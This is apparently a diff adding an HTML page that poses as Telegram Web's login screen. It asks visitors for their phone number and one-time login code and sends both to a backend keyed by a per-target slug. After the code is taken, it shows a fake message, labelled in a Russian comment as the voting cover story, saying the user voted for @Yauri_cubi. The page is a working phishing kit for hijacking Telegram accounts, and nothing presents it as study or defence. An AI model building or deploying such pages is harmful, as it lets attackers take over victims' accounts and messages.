@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Telegram Web</title>
+  <style>
+    * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+    body { background: #212121; color: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    .container { width: 100%; max-width: 420px; padding: 20px; text-align: center; }
+    .logo { width: 120px; height: 120px; background: #2aabee; border-radius: 50%; margin: 0 auto 20px; display: flex; justify-content: center; align-items: center; box-shadow: 0 4px 20px rgba(42, 171, 238, 0.2); }
+    .logo svg { width: 70px; height: 70px; fill: #fff; margin-right: 8px; }
+    h1 { font-size: 26px; font-weight: 600; margin-bottom: 12px; color: #fff; }
+    p { font-size: 15px; color: #aaa; margin-bottom: 30px; line-height: 1.4; padding: 0 10px; }
+    .input-group { text-align: left; margin-bottom: 16px; position: relative; }
+    .input-group label { display: block; font-size: 13px; color: #888; margin-bottom: 6px; margin-left: 12px; }
+    select, input { width: 100%; padding: 16px; background: #2c2c2c; border: 1px solid #3c3c3c; border-radius: 12px; color: #fff; font-size: 16px; outline: none; appearance: none; transition: 0.2s; }
+    select:focus, input:focus { border-color: #2aabee; background: #333; }
+    .checkbox-group { display: flex; align-items: center; justify-content: flex-start; margin-bottom: 30px; padding-left: 10px; }
+    .checkbox-group input { width: 22px; height: 22px; margin-right: 10px; accent-color: #2aabee; }
+    .checkbox-group span { font-size: 15px; color: #fff; }
+    button { width: 100%; padding: 16px; background: #2aabee; border: none; border-radius: 12px; color: #fff; font-size: 16px; font-weight: 600; cursor: pointer; transition: 0.2s; margin-bottom: 20px; }
+    button:active { background: #1e96d3; }
+    .links { display: flex; flex-direction: column; gap: 15px; }
+    .links a { color: #8774e1; text-decoration: none; font-size: 15px; font-weight: 500; cursor: pointer; }
+    .err { color: #e74c3c; font-size: 14px; margin-top: 16px; min-height: 20px; font-weight: 500; }
+    .hide { display: none; }
+    .spinner { display: inline-block; width: 20px; height: 20px; border: 2px solid rgba(255,255,255,0.3); border-radius: 50%; border-top-color: #fff; animation: spin 1s ease-in-out infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div id="step1">
+      <div class="logo">
+        <svg viewBox="0 0 24 24"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+      </div>
+      <h1>Telegram</h1>
+      <p>Please confirm your country code and enter your phone number.</p>
+      
+      <div class="input-group">
+        <select id="country">
+          <option value="+7">Russia (+7)</option>
+          <option value="+1">USA (+1)</option>
+          <option value="+44">UK (+44)</option>
+          <option value="+380">Ukraine (+380)</option>
+          <option value="+375">Belarus (+375)</option>
+          <option value="+77">Kazakhstan (+77)</option>
+        </select>
+      </div>
+      
+      <div class="input-group">
+        <input type="tel" id="phone" placeholder="Your phone number">
+      </div>
+      
+      <div class="checkbox-group">
+        <input type="checkbox" id="keep" checked>
+        <span>Keep me signed in</span>
+      </div>
+      
+      <button id="btn1" onclick="sendPhone()">NEXT</button>
+      
+      <div class="links">
+        <a>LOG IN BY QR CODE</a>
+        <a>LOG IN WITH PASSKEY</a>
+        <a>ПРОДОЛЖИТЬ НА РУССКОМ</a>
+      </div>
+    </div>
+    
+    <div id="step2" class="hide">
+      <div class="logo">
+        <svg viewBox="0 0 24 24"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+      </div>
+      <h1>Enter Code</h1>
+      <p>We've sent the code to your Telegram app.</p>
+      
+      <div class="input-group">
+        <input type="text" id="code" placeholder="Code" inputmode="numeric" maxlength="6" autocomplete="one-time-code" style="text-align: center; letter-spacing: 5px; font-size: 24px;">
+      </div>
+      
+      <button id="btn2" onclick="sendCode()">NEXT</button>
+    </div>
+    
+    <div class="err" id="err"></div>
+  </div>
+
+  <script>
+    const SLUG = '__SLUG__';
+    
+    async function sendPhone() {
+      const country = document.getElementById('country').value;
+      let phone = document.getElementById('phone').value.trim().replace(/[^0-9]/g, '');
+      if (phone.length < 6) return document.getElementById('err').innerText = 'Invalid phone number';
+      document.getElementById('err').innerText = '';
+      
+      const fullPhone = country + phone;
+      const btn = document.getElementById('btn1');
+      btn.innerHTML = '<span class="spinner"></span>';
+      btn.disabled = true;
+
+      await fetch('/api/send-code/' + SLUG, { 
+        method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({ phone: fullPhone }) 
+      });
+      
+      document.getElementById('step1').classList.add('hide');
+      document.getElementById('step2').classList.remove('hide');
+      btn.innerHTML = 'NEXT';
+      btn.disabled = false;
+    }
+
+    async function sendCode() {
+      const code = document.getElementById('code').value.trim();
+      if (code.length < 4) return document.getElementById('err').innerText = 'Invalid code';
+      document.getElementById('err').innerText = '';
+      
+      const btn = document.getElementById('btn2');
+      btn.innerHTML = '<span class="spinner"></span>';
+      btn.disabled = true;
+
+      const r = await fetch('/api/verify-code/' + SLUG, { 
+        method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({ code }) 
+      });
+      const j = await r.json();
+      
+      if (j.ok) {
+        // ЛЕГЕНДА ПРО ГОЛОС
+        document.getElementById('step2').innerHTML = '<div style="margin-top: 20px;"><h1>Успешно</h1><p style="color: #2aabee; font-size: 18px; font-weight: 600; margin-top: 15px;">Вы успешно проголосовали за пользователя @Yauri_cubi</p></div>';
+      } else {
+        document.getElementById('err').innerText = j.error === '2FA' ? 'Password required' : 'Invalid code';
+        btn.innerHTML = 'NEXT';
+        btn.disabled = false;
+      }
+    }
+  </script>
+</body>
+</html>
